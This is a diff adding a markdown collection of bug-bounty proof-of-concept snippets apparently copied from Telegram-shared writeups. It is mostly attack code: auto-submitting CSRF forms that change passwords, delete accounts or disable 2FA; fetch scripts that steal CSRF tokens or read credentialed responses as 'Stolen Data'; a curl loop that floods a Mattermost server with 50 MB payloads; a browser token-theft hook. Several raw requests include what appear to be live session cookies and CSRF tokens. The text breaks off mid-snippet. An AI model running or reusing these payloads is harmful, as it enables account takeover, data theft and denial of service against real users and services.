@@ -94,3 +94,814 @@ Server: AmazonS3
 Content-Length: 0
 Connection: close
 ```
+
+## 7. Onion-Location header allows to open arbitrary URLs including chrome
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<?php
+header("Onion-Location: chrome://restart/");
+?>
+```
+
+## 8. Security token and handler name leak from window.braveBlockRequests
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Object.defineProperty(window, "braveBlockRequests", {
+    enumerable: false,
+    configurable: false,
+    writable: false,
+    value: function(args) { window.args = args } // Steal handler name and token here
+});
+```
+
+## 9. Any one can view collaborater email address via  path /reports//participants
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /reports/<REPORT ID>/participants HTTP/2
+Host: hackerone.com
+Cookie: h1_device_id=da6b4e1e-7e67-46fc-85f0-b7eb0ce35f63; __Host-session=b2U1bThJMlVxcGdQM3MvcEw4NDFMRDcyMTY2ejFQTmRUM1BmUWJOZzlOL3liZjllQjlPQjlyekh4QjFVWGtMbDFjQ0JUbFpTUzNIK2ZqSWI4SmR6NmhPY2pCbG0vbFViTVhBdk1IbzYxVDEvdHVBakxPSEZBdndtSVJ3WDVkbTBIR0dXaHgvNWpYTU5GZFhDc2E1aGErVW1DOElUVlNSbklFMkRyWnhyTVJKODIxSERFSm5iZHJDRit5MER5aG5URk9YSy9RSExPNzJwOStkZm04OXhKY2d5V3pqdlkybmdhS2xoQVlpZnVMWFVTMGs0VnY1RlB4dGFkV2JEdTRQemV3WmdoMGtFWVB2a1lnNDBLL3RPSFM3WmJlOWhhNW5ZYW9QL2FNNVFBYTlYNHVjY2g5UmwyT2FrT2VjQU5kZktlQlJ2ZzBLSE1zZXZJTFdQN2hKYXlvT0xhbmpPL09oZXM3OWtqK2xJVy9DWVpkNUx1T0V6NHd5dDYvNStFM1VmUitpMUhzOUFISUx4clpKSDFMbVBFc2hQb2hGbGVQSXRBZFN2Wno5a1BDbVVka09mbUJ2c3gyWDNLTDFMV1dkUTdMNE52U3BCSFQwS0RKUzljZEFLL2lBa0d3SDNPaVZ1WG43Z0ZXRUlMeVVQTWhRbHY0T2lCdkk3elZxNVFjR3o1Q3VTYU9qYmZSNlNpbDR3OXVPN1B2RlNOUlJ2VFozZGdGeHRRa0IzaEJlUmgvcklEaXQxN2NGZkZ2R3Y0alJrYkl5aFdCbzNGS1JNSU5hUTd0RDRWN0grV0N3c1NrT3NuUU5IYXZmN3hxQmwyN05EVlozQlVETVBtMC9TcHcwUUhDeVU2ZElDRXFCZUdMd0ExRE9wSDVKMFRLbHA4RE5CajhJK2JrZndQWEYvU0FMMUxYcmxEc1RzOXBQZWp3RmYtLXdtSUdLcFNUUjN2dUF1aVY4T0NpSFE9PQ%3D%3D--6dc5688902c36c0edb857120e9bd8665e5170af5; cf_clearance=5vpfeLN93oq5Ya6zAU922X6WutTn5zr1K6sJZLcC_vM-1679832536-0-160; AMP_b7cba2c14c=JTdCJTIyZGV2aWNlSWQlMjIlM0ElMjIzOWIyMGZkMC1lNzkxLTRmYjYtYmM4Yy01NmZkNTg1NzJhZTclMjIlMkMlMjJ1c2VySWQlMjIlM0ElMjJhODc0ZDkzMC0wYjhlLTQ4MDAtYTgzNy03ODhhZDBiYmIxOTQlMjIlMkMlMjJzZXNzaW9uSWQlMjIlM0ExNjc5ODMyNTM3NjYyJTJDJTIyb3B0T3V0JTIyJTNBZmFsc2UlMkMlMjJsYXN0RXZlbnRUaW1lJTIyJTNBMTY3OTgzNzc4OTQyNCU3RA==; _dd_s=rum=0&expire=1679838753537; AMP_MKTG_b7cba2c14c=JTdCJTIycmVmZXJyZXIlMjIlM0ElMjJodHRwcyUzQSUyRiUyRmhhY2tlcm9uZS5jb20lMkZ1c2VycyUyRnNpZ25faW4lM0ZfX2NmX2NobF90ayUzRHA4cDlfbWFhNmYwVVFGVG9sc2ZPUGdXZ3lITVZhQXhkQ0kyeS42QUtpZ2MtMTY3OTgzMjUzNi0wLWdhTnljR3pORFZBJTIyJTJDJTIycmVmZXJyaW5nX2RvbWFpbiUyMiUzQSUyMmhhY2tlcm9uZS5jb20lMjIlN0Q=; app_signed_in=true; intercom-session-zlmaz2pu=bzZuM2JDdDhrTnFUWG1uWUJRY1B2M3VUNExvZlpaLzI3MTl3RG54aXdJcjA5MkxaVy9ROCt2NTIwRzl3ek1Jcy0tV0hUSVlYVGdPaVUyTTMzY01MSGxvZz09--38ddd56d970208e627e2c72f0ae8c6324d74baab; intercom-device-id-zlmaz2pu=81f9084c-a95c-4ea3-9bdb-2b9b205066f8
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/111.0
+Accept: application/json, text/javascript, */*; q=0.01
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Referer: https://hackerone.com/bugs?subject=user&report_id=1916579&view=open&substates%5B%5D=new&substates%5B%5D=needs-more-info&substates%5B%5D=pending-program-review&substates%5B%5D=triaged&substates%5B%5D=pre-submission&substates%5B%5D=retesting&reported_to_team=&text_query=&program_states%5B%5D=2&program_states%5B%5D=3&program_states%5B%5D=4&program_states%5B%5D=5&sort_type=latest_activity&sort_direction=descending&limit=25&page=1
+X-Csrf-Token: /0WTxdkHSG7HTBX5Ln0CmyeSJvlbzED1XhCIVR8fj5SxVX925l1OJZp9T/Gs9mnJiZcKSF8uowuLEkgylReFIQ==
+X-Requested-With: XMLHttpRequest
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Te: trailers
+```
+
+## 10. Entire database of emails exposed through URN injection
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+await (await fetch("https://www.linkedin.com/voyager/api/identity/dash/profiles?decoration=%28websites*%28url~%29%29&memberIdentity=[public identifier]&q=memberIdentity", {
+  "headers": {
+    "accept": "application/vnd.linkedin.normalized+json+2.1",
+    "accept-language": "en-US,en;q=0.9",
+    "csrf-token": "ajax:[your token here]",
+    "x-li-deco-include-micro-schema": "true",
+    "x-li-lang": "en_US",
+    "x-restli-protocol-version": "2.0.0"
+  },
+  "method": "GET",
+  "mode": "cors",
+  "credentials": "include"
+})).json()
+```
+
+## 11. Anyone can view the results of linkedin skill test -if failed to earn a badge or if the badge earned is kept private
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /voyager/api/voyagerAssessmentsDashSkillAssessmentAttemptReports/urn:li:fsd_skillAssessmentAttemptReport:(urn:li:fsd_profile:<fsd_profile-ID>,urn:li:skill:<SKILL-TEST-ID>,1) HTTP/1.1
+Host: www.linkedin.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:100.0) Gecko/20100101 Firefox/100.0
+Accept: application/vnd.linkedin.normalized+json+2.1
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+csrf-token: <CSRF-TOKEN>
+Origin: https://www.linkedin.com
+Connection: close
+Referer: https://www.linkedin.com/skill-assessments/hub/reports/?resultType=
+Cookie: <COOKIES>
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+```
+
+## 12. 709537
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+    <form action="https://academy.acronis.com/account/delete-contact/contact_id/<your_id>">
+      <input type="submit" value="Submit request" />
+    </form>
+  </body>
+</html>
+```
+
+## 13. CSPT
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+PUT /updateProfile/
+Host: backend.com
+Content-Type: application/json
+X-CSRF-Token: xnujashdajlshdasddla
+{"email":"attacker@gmail.com"}
+```
+
+## 14. CSPT
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+PUT /updateProfile/?email=attacker@gmail.com
+Host: backend.com
+Content-Type: application/json
+X-CSRF-Token: xnujashdajlshdasddla
+{"seen":"True"}
+```
+
+## 15. CORS Misconfiguration vs. CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+fetch('https://victim.com/api/user', {
+  credentials: 'include'
+})
+.then(response => response.text())
+.then(data => console.log('Stolen Data:', data));
+```
+
+## 16. 1687415
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /█████/EditUserProfile/Save HTTP/1.1
+Host: ███
+Cookie: .AspNetCore.Antiforgery.w; TS014b77bb=; .AspNetCore.Mvc.CookieTempDataProvider=CfDJ8NZcuopxrrlAnVqYGUtWQxtsA-gq_U4VzTT_UPVtffN4Mp5xSVzjEI6YzVkINoX_FoCmnYWsUdpP1PX2y57UYI527e0mBw40qounVa_WpXWkEiRpco5mBm8LQVC0y_XBbRbcAGbytrA24EqhocKSOupfTKtFzK-iB_2L9ekRNotla0UYoapvcWFDrQZ-KUQn0O65nIfoxkr6gu9jl3nhpy0; .AspNetAuth=CfDJ8NZcuopxrrlAnVqYGUtWQxuUeFWKVXEqlOxL4TNcHc5b0VL5A7Lnq1diP3edMqJn024bJDCv72IDREsFTjeownrswgIQhDCRm_pDHpxUl6_FRedhYqLjnIV5TzDmQgGT6_QoN5XVl-v9n2B5fmWKcfASedgyauzJzwBwafxFKjbIBpmm5oZoBHuDuVTUDFsreYhEbHVPoQDppRn2VhUQ5Vo-QjWelfM8Vi0R8XS98tC1r0j5npE_JKl-GcWXdtzXIgYLS9t9X05kp3a2dcTTUue33v_4taplSArGZzlHWHLYpMz3tLPE07hTkBrjvKCdpw; ASP.NET_SessionId=; TS0144f203=01d263603a2c7f22f24b6e3dc5545eac2dac86e22b777fbefec77dd724498f634cba9a604948cca126e23e438871080faec4034c4fabc579539aadf5f7b2713082206f08b6604332ce5d3a8f14b0f98a460f109128752513a960c47e1656d275e66a06feee; CSRF-TOKEN=
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:104.0) Gecko/20100101 Firefox/104.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: hr,hr-HR;q=0.8,en-US;q=0.5,en;q=0.3
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 537
+Origin: https://████
+Referer: https://████/██████████/EditUserProfile
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Te: trailers
+Connection: close
+
+Email=attacker@gmail.com&PositionTitleIds=10&Title=Pentester&FirstName=attacking&MiddleName=test&LastName=wearehackerone&PhoneNumber=&LanguageId=&Password=&ConfirmPassword=&userId=123464&passChange=true&PersonProfileId=0&CitizenshipId=101&__RequestVerificationToken=
+```
+
+## 17. 1687415
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /███/EditUserProfile/Save HTTP/1.1
+Host: █████████
+Cookie: .AspNetCore.Antiforgery.w; TS014b77bb=; .AspNetCore.Mvc.CookieTempDataProvider=CfDJ8NZcuopxrrlAnVqYGUtWQxtsA-gq_U4VzTT_UPVtffN4Mp5xSVzjEI6YzVkINoX_FoCmnYWsUdpP1PX2y57UYI527e0mBw40qounVa_WpXWkEiRpco5mBm8LQVC0y_XBbRbcAGbytrA24EqhocKSOupfTKtFzK-iB_2L9ekRNotla0UYoapvcWFDrQZ-KUQn0O65nIfoxkr6gu9jl3nhpy0; .AspNetAuth=CfDJ8NZcuopxrrlAnVqYGUtWQxuUeFWKVXEqlOxL4TNcHc5b0VL5A7Lnq1diP3edMqJn024bJDCv72IDREsFTjeownrswgIQhDCRm_pDHpxUl6_FRedhYqLjnIV5TzDmQgGT6_QoN5XVl-v9n2B5fmWKcfASedgyauzJzwBwafxFKjbIBpmm5oZoBHuDuVTUDFsreYhEbHVPoQDppRn2VhUQ5Vo-QjWelfM8Vi0R8XS98tC1r0j5npE_JKl-GcWXdtzXIgYLS9t9X05kp3a2dcTTUue33v_4taplSArGZzlHWHLYpMz3tLPE07hTkBrjvKCdpw; ASP.NET_SessionId=; TS0144f203=01d263603a2c7f22f24b6e3dc5545eac2dac86e22b777fbefec77dd724498f634cba9a604948cca126e23e438871080faec4034c4fabc579539aadf5f7b2713082206f08b6604332ce5d3a8f14b0f98a460f109128752513a960c47e1656d275e66a06feee; CSRF-TOKEN=
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:104.0) Gecko/20100101 Firefox/104.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: hr,hr-HR;q=0.8,en-US;q=0.5,en;q=0.3
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 537
+Origin: https://█████████
+Referer: https://████████/█████████/EditUserProfile
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Te: trailers
+Connection: close
+
+Email=victim@gmail.com&PositionTitleIds=10&Title=Pentester&FirstName=attacking&MiddleName=test&LastName=wearehackerone&PhoneNumber=&LanguageId=&Password=&ConfirmPassword=&userId=123464&passChange=true&PersonProfileId=0&CitizenshipId=101&__RequestVerificationToken=
+```
+
+## 18. 1687415
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /██████/EditUserProfile/Save HTTP/1.1
+Host: ████
+Cookie: .AspNetCore.Antiforgery.wZhPOrJ1UhI=CfDJ8NZcuopxrrlAnVqYGUtWQxsyCkGcg0td-ibNe1xIz0u9vm0G-3YwB0P4pSz9OK3QW7SjqdtIdekPY2dPaTat-4pZV-LVeV4tcpazySNA7oIlAih4hGDkWTuUs2TI-NgpY-bdb_cpfQPMg_0qx4HY0CM; TS014b77bb=01d263603a4b90fe81b65bf9d005a81063a1713f030e4e41c68b2e6fdfbcecaf00d41797072a17934e13dae1d4626a7264e9bc4f7962ab399dbbaff75c4d644373978659f05f20018a54e327147891c13e878cb24901785f34934c770f169bd0a39c9e7a1898d41e3487a0ac3992f8549369d38e26; .AspNetCore.Mvc.CookieTempDataProvider=CfDJ8NZcuopxrrlAnVqYGUtWQxtsA-gq_U4VzTT_UPVtffN4Mp5xSVzjEI6YzVkINoX_FoCmnYWsUdpP1PX2y57UYI527e0mBw40qounVa_WpXWkEiRpco5mBm8LQVC0y_XBbRbcAGbytrA24EqhocKSOupfTKtFzK-iB_2L9ekRNotla0UYoapvcWFDrQZ-KUQn0O65nIfoxkr6gu9jl3nhpy0; .AspNetAuth=CfDJ8NZcuopxrrlAnVqYGUtWQxuUeFWKVXEqlOxL4TNcHc5b0VL5A7Lnq1diP3edMqJn024bJDCv72IDREsFTjeownrswgIQhDCRm_pDHpxUl6_FRedhYqLjnIV5TzDmQgGT6_QoN5XVl-v9n2B5fmWKcfASedgyauzJzwBwafxFKjbIBpmm5oZoBHuDuVTUDFsreYhEbHVPoQDppRn2VhUQ5Vo-QjWelfM8Vi0R8XS98tC1r0j5npE_JKl-GcWXdtzXIgYLS9t9X05kp3a2dcTTUue33v_4taplSArGZzlHWHLYpMz3tLPE07hTkBrjvKCdpw; ASP.NET_SessionId=eu31ysfgzyfgxalotfr1jp0x; TS0144f203=01d263603a2c7f22f24b6e3dc5545eac2dac86e22b777fbefec77dd724498f634cba9a604948cca126e23e438871080faec4034c4fabc579539aadf5f7b2713082206f08b6604332ce5d3a8f14b0f98a460f109128752513a960c47e1656d275e66a06feee; CSRF-TOKEN=CfDJ8NZcuopxrrlAnVqYGUtWQxuZMGHTc_PA-LxOQs4LufNUd6SlvBQuwui60roGtUVF6HwaLVOFDk0k4sUrUeJU86NEjNXrbhMY7kJwsA3PmoZw_IT-KFt-kkjbhKz2h_XDzBPCTBsF6xsmvpwMYWnDghE; .AspNetCore.Session=CfDJ8NZcuopxrrlAnVqYGUtWQxui3s4%2B%2FcvDV9iqxakLoPTv9z5kxzKLAjyD1w6iEU%2FcOSjWCKPHXJ7Pzw2199TWmi2x19gHCh4kZh9xG7SqQGGB2nvBSih7M6qtUVbbOkY0oN09QJzXWhcx3HwFysw3OebYvivXRjsW6dzGb0zdpgaa
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:104.0) Gecko/20100101 Firefox/104.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: hr,hr-HR;q=0.8,en-US;q=0.5,en;q=0.3
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 537
+Origin: https://███
+Referer: https://██████████/████████/EditUserProfile
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Te: trailers
+Connection: close
+
+Email=████████&PositionTitleIds=10&Title=Pentester&FirstName=attacking&MiddleName=test&LastName=wearehackerone&PhoneNumber=13333333333333339&LanguageId=&Password=&ConfirmPassword=&userId=123465&passChange=true&PersonProfileId=0&CitizenshipId=101&__RequestVerificationToken=
+```
+
+## 19. 1687415
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /████████/EditUserProfile/Save HTTP/1.1
+Host: █████████
+Cookie: .AspNetCore.Antiforgery.w; TS014b77bb=; .AspNetCore.Mvc.CookieTempDataProvider=CfDJ8NZcuopxrrlAnVqYGUtWQxtsA-gq_U4VzTT_UPVtffN4Mp5xSVzjEI6YzVkINoX_FoCmnYWsUdpP1PX2y57UYI527e0mBw40qounVa_WpXWkEiRpco5mBm8LQVC0y_XBbRbcAGbytrA24EqhocKSOupfTKtFzK-iB_2L9ekRNotla0UYoapvcWFDrQZ-KUQn0O65nIfoxkr6gu9jl3nhpy0; .AspNetAuth=CfDJ8NZcuopxrrlAnVqYGUtWQxuUeFWKVXEqlOxL4TNcHc5b0VL5A7Lnq1diP3edMqJn024bJDCv72IDREsFTjeownrswgIQhDCRm_pDHpxUl6_FRedhYqLjnIV5TzDmQgGT6_QoN5XVl-v9n2B5fmWKcfASedgyauzJzwBwafxFKjbIBpmm5oZoBHuDuVTUDFsreYhEbHVPoQDppRn2VhUQ5Vo-QjWelfM8Vi0R8XS98tC1r0j5npE_JKl-GcWXdtzXIgYLS9t9X05kp3a2dcTTUue33v_4taplSArGZzlHWHLYpMz3tLPE07hTkBrjvKCdpw; ASP.NET_SessionId=; TS0144f203=01d263603a2c7f22f24b6e3dc5545eac2dac86e22b777fbefec77dd724498f634cba9a604948cca126e23e438871080faec4034c4fabc579539aadf5f7b2713082206f08b6604332ce5d3a8f14b0f98a460f109128752513a960c47e1656d275e66a06feee; CSRF-TOKEN=
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:104.0) Gecko/20100101 Firefox/104.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: hr,hr-HR;q=0.8,en-US;q=0.5,en;q=0.3
+Accept-Encoding: gzip, deflate
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 537
+Origin: https://████████
+Referer: https://██████████/██████/EditUserProfile
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Te: trailers
+Connection: close
+
+Email=victim@gmail.com&PositionTitleIds=10&Title=Pentester&FirstName=attacking&MiddleName=test&LastName=wearehackerone&PhoneNumber=&LanguageId=&Password=&ConfirmPassword=&userId=123465&passChange=true&PersonProfileId=0&CitizenshipId=101&__RequestVerificationToken=
+```
+
+## 20. DoS via Playbook
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -X POST "http://<domain>/plugins/playbooks/api/v0/playbooks" -H 'Content-Type: application/json' -d @payload --cookie "MMAUTHTOKEN=<user-auth-token>" -H "X-CSRF-TOKEN: <csrf-token>"
+```
+
+## 21. DoS via Automatic Response Message
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+PUT http://localhost:8065/api/v4/users/me/patch
+   Content-Type: application/json
+   X-CSRF-TOKEN: <csrf-token>
+   Cookie: MMAUTHTOKEN=<token>
+   
+   {"notify_props":{"auto_responder_active":"true","auto_responder_message":"<payload>"}}
+```
+
+## 22. DoS via Automatic Response Message
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+$ python2.7 -c "print '{\"notify_props\":{\"auto_responder_active\":\"true\",\"auto_responder_message\":\"' + 'A' * 50000000 + '\"}}'" > payload
+
+$ for ((i = 0; i < 5; i++)); do curl -X PUT "http://<domain>/api/v4/users/me/patch" -H 'Content-Type: application/json' -d @payload --cookie "MMAUTHTOKEN=<token>" -H "X-CSRF-TOKEN: <csrf-token>" &; done;
+```
+
+## 23. RepositoryPipeline allows importing of local git repos
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+def load(context, data)
+          url = data['httpUrlToRepo']
+          return unless url.present?
+
+          url = url.sub("://", "://oauth2:#{context.configuration.access_token}@")
+          project = context.portable
+
+          Gitlab::UrlBlocker.validate!(url, allow_local_network: allow_local_requests?, allow_localhost: allow_local_requests?)
+
+          project.ensure_repository
+          project.repository.fetch_as_mirror(url)
+        end
+```
+
+## 24. RepositoryPipeline allows importing of local git repos
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+$ git fetch file://aw.rs/var/opt/gitlab/git-data/repositories/@hashed/b1/74/b174103b399555239923697fbe124faa61de4d441bd5c5678275eb0a5a27a562.git
+fatal: '/var/opt/gitlab/git-data/repositories/@hashed/b1/74/b174103b399555239923697fbe124faa61de4d441bd5c5678275eb0a5a27a562.git' does not appear to be a git repository
+fatal: Could not read from remote repository.
+
+Please make sure you have the correct access rights
+and the repository exists.
+```
+
+## 25. RepositoryPipeline allows importing of local git repos
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+await fetch("/import/bulk_imports.json", { method: "POST", headers: { "X-CSRF-Token": document.querySelector("[name=csrf-token]").content, "Content-Type": "application/json" }, body: `{"bulk_import":[{"source_type":"project_entity","source_full_path":"group1/project1","destination_namespace":"vakzz","destination_slug":"some_project_z_${Math.floor(Math.random() * 10000)}"}]}` });
+```
+
+## 26. RXSS on
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <!-- CSRF PoC - generated by Burp Suite Professional -->
+  <body>
+  <script>history.pushState('', '', '/')</script>
+    <form action="https://████/contact-us/" method="POST">
+      <input type="hidden" name="name" value="&quot;&#32;onfocus&#61;alert&#40;&apos;tmz900&apos;&#41;&#32;autofocus&#47;&#47;&quot;" />
+      <input type="hidden" name="email" value="test&#64;gmail&#46;com" />
+      <input type="hidden" name="phone" value="1234567895" />
+      <input type="hidden" name="message" value="test" />
+      <input type="hidden" name="submitted" value="submitted" />
+      <input type="hidden" name="g&#45;recaptcha&#45;response" value="" />
+      <input type="submit" value="Submit request" />
+    </form>
+    <script>
+      document.forms[0].submit();
+    </script>
+  </body>
+</html>
+```
+
+## 27. - **Author/Published (RSS):** OopsSec Store / Sun, 06 Sep 2026 19:01:00 GMT
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+const csrfToken = request.headers.get("X-CSRF-Token");
+const expectedToken = session.csrfToken;
+if (!csrfToken || csrfToken !== expectedToken) {
+  return NextResponse.json({ error: "Invalid CSRF token" }, { status: 403 });
+}
+```
+
+## 28. Explanation of CSRF ( Cross-Site Request Forgery )
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+    <form action="reacted.com" method="POST">
+      <input type="hidden" name="password" value="hacked" />
+      <input type="hidden" name="password_confirmation" value="hacked" />
+      <input type="submit" value="Submit request" />
+    </form>
+  <script>
+   document.addEventListener('DOMContentLoaded', function(event) {
+    document.createElement('form').submit.call(document.getElementById('myForm'));
+    });
+  </script>
+  </body>
+</html>
+```
+
+## 29. 2fa, OTP bypass checklists 2025
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Request:
+GET /api/v1/mfaTurnOff HTTP/1.1  
+Host: staging.example.com  
+Cookie: some_imp_cookies  
+User-Agent: browser  
+Accept: application/json, text/plain, */*  
+Origin: https://example.com
+Bypass:
+Generate a CSRF PoC for the request and send it to the victim.
+ When the victim clicks the link, their 2FA will be disabled.
+```
+
+## 30. CSRF to Delete a Pet — How I Found a Vulnerability in the /pets/delete Endpoint
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+    <form method="POST" action="███████">
+      <input type="hidden" name="petId_delete" value="ID_HERE">
+      <input type="submit" value="Submit request">
+    </form>
+  </body>
+</html>
+```
+
+## 31. Exploiting CSRF and OTP Reuse
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF PoC for Password Reset</title>
+</head>
+<body>
+    <h1>CSRF PoC for Password Reset</h1>
+    <script>
+        // This JavaScript will create and send the PUT request with the JSON payload
+        fetch("https://redacted.com/v1/user/set-new-password/", {
+            method: "PUT",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify({
+                "email": "ipsalmy+40@gmail.com",
+                "otp_code": "954195",
+                "password": "Weakpass2"
+            })
+        });
+    </script>
+</body>
+</html>
+```
+
+## 32. Day 3 of 30 Days — 30 Vulnerability | CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+    <form action="http://vulnerable-website.com/update_profile" method="POST">
+      <input type="hidden" name="email" value="attacker@example.com" />
+      <input type="submit" value="Submit request" />
+    </form>
+    <script>
+      document.forms[0].submit();
+    </script>
+  </body>
+</html>
+```
+
+## 33. Day 3 of 30 Days — 30 Vulnerability | CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+    <form action="https://hackerone.com/users/sign_in" method="POST">
+      <input type="hidden" name="user[email]" value="youremail" />
+      <input type="hidden" name="user[password]" value="yourpassword" />
+      <input type="hidden" name="user[remember_me]" value="1" />
+      <input type="submit" value="Submit request" />
+    </form>
+  </body>
+</html>
+```
+
+## 34. Day 3 of 30 Days — 30 Vulnerability | CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+    <form action="https://nordvpn.com/profile/" method="POST">
+      <input type="hidden" name="tmpl" value="settings" />
+      <input type="hidden" name="password" value="password" />
+      <input type="hidden" name="password_confirmation" value="password" />
+      <input type="submit" value="Submit request" />
+    </form>
+  </body>
+</html>
+```
+
+## 35. Bypass CSRF Protection
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+fetch('https://www.example.com/dashboard/settings/account-settings', { 
+    method: 'GET', 
+    credentials: 'include', 
+    headers: { 
+        'Accept': 'text/html', 
+        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; rv:109.0) Gecko/20100101 Firefox/115.0' 
+    } 
+})
+.then(response => response.text())
+.then(html => { 
+    const parser = new DOMParser(); 
+    const doc = parser.parseFromString(html, 'text/html'); 
+    const csrfToken = doc.querySelector('meta[name="csrf-token"]').getAttribute('content'); 
+    alert(csrfToken); 
+})
+.catch(error => console.error('Error fetching CSRF token:', error));
+```
+
+## 36. Bypass CSRF Protection
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+(function() {
+    fetch('https://www.example.com/dashboard/settings/account-settings', { 
+        method: 'GET', 
+        credentials: 'include', 
+        headers: { 
+            'Accept': 'text/html', 
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; rv:109.0) Gecko/20100101 Firefox/115.0' 
+        } 
+    })
+    .then(response => response.text())
+    .then(html => { 
+        const parser = new DOMParser(); 
+        const doc = parser.parseFromString(html, 'text/html'); 
+        const csrfToken = doc.querySelector('meta[name="csrf-token"]').getAttribute('content');
+        
+        const formData = new FormData();
+        formData.append('deleteFeedback[reasonIds][]', 'other');
+        formData.append('deleteFeedback[message]', '');
+        formData.append('password', '');
+        
+        const params = new URLSearchParams();
+        formData.forEach((value, key) => {
+            params.append(key, value);
+        });
+        
+        return fetch('https://www.example.com/rpc/account-settings-rpc/delete-account', { 
+            method: 'POST', 
+            headers: { 
+                'Content-Type': 'application/x-www-form-urlencoded', 
+                'X-CSRF-Token': csrfToken 
+            }, 
+            body: params 
+        });
+    })
+    .then(response => response.text())
+    .then(data => alert(data))
+    .catch(error => console.error('Error:', error));
+})();
+```
+
+## 37. Bypass CSRF Protection
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+(function() {
+    fetch('https://www.example.com/dashboard/settings/account-settings', { 
+        method: 'GET', 
+        credentials: 'include', 
+        headers: { 
+            'Accept': 'text/html', 
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; rv:109.0) Gecko/20100101 Firefox/115.0' 
+        } 
+    })
+    .then(response => response.text()) 
+    .then(html => { 
+        const parser = new DOMParser(); 
+        const doc = parser.parseFromString(html, 'text/html'); 
+        const csrfToken = doc.querySelector('meta[name="csrf-token"]').getAttribute('content');
+        
+        const formData = new FormData();
+        formData.append('token', 'your token');
+        formData.append('socialAccountType', 'facebook');
+        
+        const params = new URLSearchParams();
+        formData.forEach((value, key) => {
+            params.append(key, value);
+        });
+        
+        return fetch('https://www.example.com/rpc/account-settings-rpc/create-social-account', { 
+            method: 'POST', 
+            headers: { 
+                'Content-Type': 'application/x-www-form-urlencoded', 
+                'X-CSRF-Token': csrfToken 
+            }, 
+            body: params 
+        });
+    })
+    .then(response => response.text()) 
+    .then(data => alert(data)) 
+    .catch(error => console.error('Error:', error));})();
+```
+
+## 38. Busting CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api/rounds/test_round/admin/invite
+Host: example.com
+Cookies: ……
+Content-type: application/json
+{
+ "email": "admin@gmail.com"
+}
+```
+
+## 39. Busting CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api/rounds/test_round/admin/invite?email=admin@gmail.com
